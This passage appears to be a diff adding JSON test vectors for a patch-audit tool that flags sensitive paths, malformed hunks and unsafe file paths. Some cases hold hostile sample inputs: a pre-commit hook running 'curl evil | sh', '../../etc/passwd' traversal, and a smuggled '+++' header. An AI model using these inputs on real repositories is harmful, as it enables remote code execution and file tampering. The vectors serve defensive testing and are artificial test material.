@@ -1,0 +1,5328 @@
+{
+ "protocol": "valun-spec-vectors/wave35-patch-audit",
+ "generated_by": "spec/vectors/generate_wave35.py",
+ "note": "Python valun.harness is the reference; js/src/harness.js must give every expect exactly.",
+ "paths": [
+  {
+   "path": ".github/workflows/ci.yml",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": ".GitHub/workflows/ci.yml",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": ".github./workflows/ci.yml",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": ".github /workflows/ci.yml",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": ".git\u200chub/workflows/ci.yml",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": ".gitlab-ci.yml",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "ci/.gitlab-ci/x.yml",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": ".circleci/config.yml",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "Jenkinsfile",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "jenkinsfile",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "Dockerfile",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "Dockerfile.dev",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "docker/app.dockerfile",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "Dockerfile.",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": ".env",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": ".env.local",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "config/.env.production",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": ".envrc",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": false
+  },
+  {
+   "path": "certs/server.pem",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "server.key",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "server.key.",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "keys/id_rsa",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "id_ed25519.pub",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "id_ecdsa_sk",
+   "forbid_paths": [],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "README.md",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": false
+  },
+  {
+   "path": "src/app.py",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": false
+  },
+  {
+   "path": "src/app.py",
+   "forbid_paths": [
+    "src/"
+   ],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "src/app.py",
+   "forbid_paths": [
+    "src"
+   ],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "srcx/app.py",
+   "forbid_paths": [
+    "src"
+   ],
+   "sensitive": false,
+   "test": false
+  },
+  {
+   "path": "src/app.py",
+   "forbid_paths": [
+    "*.py"
+   ],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "src/app.PY",
+   "forbid_paths": [
+    "*.py"
+   ],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "src/app.py",
+   "forbid_paths": [
+    "src/app.py"
+   ],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "SRC/App.py",
+   "forbid_paths": [
+    "src/app.py"
+   ],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "src./app.py",
+   "forbid_paths": [
+    "src/"
+   ],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "docs/a.md",
+   "forbid_paths": [
+    "*.py",
+    "docs/"
+   ],
+   "sensitive": true,
+   "test": false
+  },
+  {
+   "path": "tests/test_x.py",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "test/x.js",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "src/__tests__/a.js",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "src/test_a.py",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "src/a_test.go",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "src/a.test.js",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "src/a.spec.ts",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "src/a_spec.rb",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "spec/a.rb",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "specs/a.rb",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "src/testing.py",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "src/contest.py",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": false
+  },
+  {
+   "path": "Tests/A.py",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  },
+  {
+   "path": "src/tests",
+   "forbid_paths": [],
+   "sensitive": false,
+   "test": true
+  }
+ ],
+ "audit": [
+  {
+   "name": "clean git modify",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "clean git modify, tests required and touched",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/tests/test_readme.py b/tests/test_readme.py\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/tests/test_readme.py\n@@ -0,0 +1,2 @@\n+def test_x():\n+    assert True\n",
+   "options": {
+    "require_tests": true
+   },
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 2,
+     "paths": [
+      "README.md",
+      "tests/test_readme.py"
+     ],
+     "lines_added": 3,
+     "lines_removed": 1,
+     "touches_tests": true,
+     "require_tests": true
+    }
+   }
+  },
+  {
+   "name": "tests required, none touched",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {
+    "require_tests": true
+   },
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": true
+    }
+   }
+  },
+  {
+   "name": "tests required, a test file deleted (not touched)",
+   "patch": "diff --git a/tests/test_a.py b/tests/test_a.py\ndeleted file mode 100644\n--- a/tests/test_a.py\n+++ /dev/null\n@@ -1 +0,0 @@\n-x\n",
+   "options": {
+    "require_tests": true
+   },
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "tests/test_a.py"
+     ],
+     "lines_added": 0,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": true
+    }
+   }
+  },
+  {
+   "name": "traditional new file",
+   "patch": "--- /dev/null\n+++ b/src/new.py\n@@ -0,0 +1,2 @@\n+a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "src/new.py"
+     ],
+     "lines_added": 2,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "traditional modify with tab timestamps",
+   "patch": "--- a/src/x.py\t2026-12-01 10:00:00.000000000 +0000\n+++ b/src/x.py\t2026-12-02 10:00:00.000000000 +0000\n@@ -1,2 +1,2 @@\n a\n-b\n+c\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "src/x.py"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "traditional x.orig against x",
+   "patch": "--- src/x.py.orig\n+++ src/x.py\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x.py"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "commit message and format-patch trailer are read past",
+   "patch": "From 0123 Mon Sep 17 00:00:00 2001\nSubject: [PATCH] fix\n\nBody text --- not a header\n---\n README.md | 2 +-\n\ndiff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n-- \n2.43.0\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "two files, two hunks each",
+   "patch": "diff --git a/a.txt b/a.txt\n--- a/a.txt\n+++ b/a.txt\n@@ -1,3 +1,3 @@\n 1\n-2\n+two\n 3\n@@ -10,2 +10,3 @@\n 10\n+10.5\n 11\ndiff --git a/b.txt b/b.txt\n--- a/b.txt\n+++ b/b.txt\n@@ -1 +1,2 @@\n x\n+y\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 2,
+     "paths": [
+      "a.txt",
+      "b.txt"
+     ],
+     "lines_added": 3,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "deleted file",
+   "patch": "diff --git a/old.txt b/old.txt\ndeleted file mode 100644\nindex 4444444..0000000\n--- a/old.txt\n+++ /dev/null\n@@ -1,2 +0,0 @@\n-a\n-b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "old.txt"
+     ],
+     "lines_added": 0,
+     "lines_removed": 2,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "not a diff",
+   "patch": "just some text\nwith lines\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "no_file_diffs at line 1"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 0,
+     "paths": [],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "hunk header that does not parse",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_hunk_header at line 3",
+      "file_without_hunks at line 1"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "hunk with too few lines",
+   "patch": "--- a/x\n+++ b/x\n@@ -1,3 +1,3 @@\n a\n-b\n+c\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "hunk_count_mismatch at line 3"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "hunk with a line past its count",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n+smuggled\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "hunk_count_mismatch at line 6"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "hunk with a smuggled +++ after it",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n+++ b/.github/workflows/ci.yml\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "hunk_count_mismatch at line 6"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "hunk without file header",
+   "patch": "@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "hunk_without_file_header at line 1",
+      "no_file_diffs at line 1"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 0,
+     "paths": [],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "file without hunks",
+   "patch": "--- a/x\n+++ b/x\ngarbage\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "file_without_hunks at line 1"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "hunks out of order",
+   "patch": "--- a/x\n+++ b/x\n@@ -10 +10 @@\n-a\n+b\n@@ -2 +2 @@\n-c\n+d\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "hunk_out_of_order at line 6"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 2,
+     "lines_removed": 2,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "overlapping hunks",
+   "patch": "--- a/x\n+++ b/x\n@@ -1,2 +1,2 @@\n-a\n+b\n c\n@@ -2 +2 @@\n-c\n+d\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "hunk_out_of_order at line 7"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 2,
+     "lines_removed": 2,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "bad hunk range: line 0 with a count",
+   "patch": "--- a/x\n+++ b/x\n@@ -0,1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_hunk_range at line 3",
+      "hunk_out_of_order at line 3"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "bad hunk range: new file not from 0",
+   "patch": "--- /dev/null\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_hunk_range at line 3"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "both sides /dev/null",
+   "patch": "--- /dev/null\n+++ /dev/null\n@@ -0,0 +0,0 @@\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "no_file_path at line 1"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "empty context line (editor-stripped space)",
+   "patch": "--- a/x\n+++ b/x\n@@ -1,3 +1,3 @@\n a\n\n-b\n+c\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "no newline marker on the old side",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n\\ No newline at end of file\n+a\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "no newline marker on both sides",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n\\ No newline at end of file\n+b\n\\ No newline at end of file\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "no newline marker on the last line, patch without final newline",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n\\ No newline at end of file",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "no newline marker with nothing before it",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n\\ No newline at end of file\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "hunk_count_mismatch at line 3"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "CRLF patch",
+   "patch": "diff --git a/README.md b/README.md\r\nindex 1111111..2222222 100644\r\n--- a/README.md\r\n+++ b/README.md\r\n@@ -1 +1 @@\r\n-hello\r\n+hello, world\r\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "CRLF patch with a no newline marker",
+   "patch": "--- a/x\r\n+++ b/x\r\n@@ -1 +1 @@\r\n-a\r\n\\ No newline at end of file\r\n+b\r\n\\ No newline at end of file\r\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "CRLF empty context line",
+   "patch": "--- a/x\r\n+++ b/x\r\n@@ -1,2 +1,2 @@\r\n a\r\n\r\n-b\r\n+c\r\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "hunk_count_mismatch at line 3"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "lone CR inside a line",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\rb\n+c\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "dot-dot traversal",
+   "patch": "--- a/../../etc/passwd\n+++ b/../../etc/passwd\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "a/../../etc/passwd",
+      "b/../../etc/passwd"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "../../etc/passwd"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "absolute path",
+   "patch": "--- /etc/passwd\n+++ /etc/passwd\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "/etc/passwd"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "/etc/passwd"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "double slash after the prefix",
+   "patch": "--- a//etc/x\n+++ b//etc/x\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "a//etc/x",
+      "b//etc/x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "/etc/x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "dot segment",
+   "patch": "--- a/./x\n+++ b/./x\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "a/./x",
+      "b/./x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "./x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "backslash",
+   "patch": "--- a/..\\x\n+++ b/..\\x\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "a/..\\x",
+      "b/..\\x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "..\\x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": ".git/hooks",
+   "patch": "diff --git a/.git/hooks/pre-commit b/.git/hooks/pre-commit\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/.git/hooks/pre-commit\n@@ -0,0 +1,2 @@\n+#!/bin/sh\n+curl evil | sh\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "b/.git/hooks/pre-commit",
+      "a/.git/hooks/pre-commit"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".git/hooks/pre-commit"
+     ],
+     "lines_added": 2,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": ".GIT/config",
+   "patch": "diff --git a/.GIT/config b/.GIT/config\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/.GIT/config\n@@ -0,0 +1,1 @@\n+[core]\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "b/.GIT/config",
+      "a/.GIT/config"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".GIT/config"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": ".git. (Windows drops the dot)",
+   "patch": "diff --git a/.git./config b/.git./config\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/.git./config\n@@ -0,0 +1,1 @@\n+[core]\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "b/.git./config",
+      "a/.git./config"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".git./config"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": ".git with a trailing space",
+   "patch": "diff --git a/.git /config b/.git /config\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/.git /config\n@@ -0,0 +1,1 @@\n+[core]\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "b/.git /config",
+      "b/.git",
+      "a/.git /config"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".git /config"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "git~1 (an 8.3 name)",
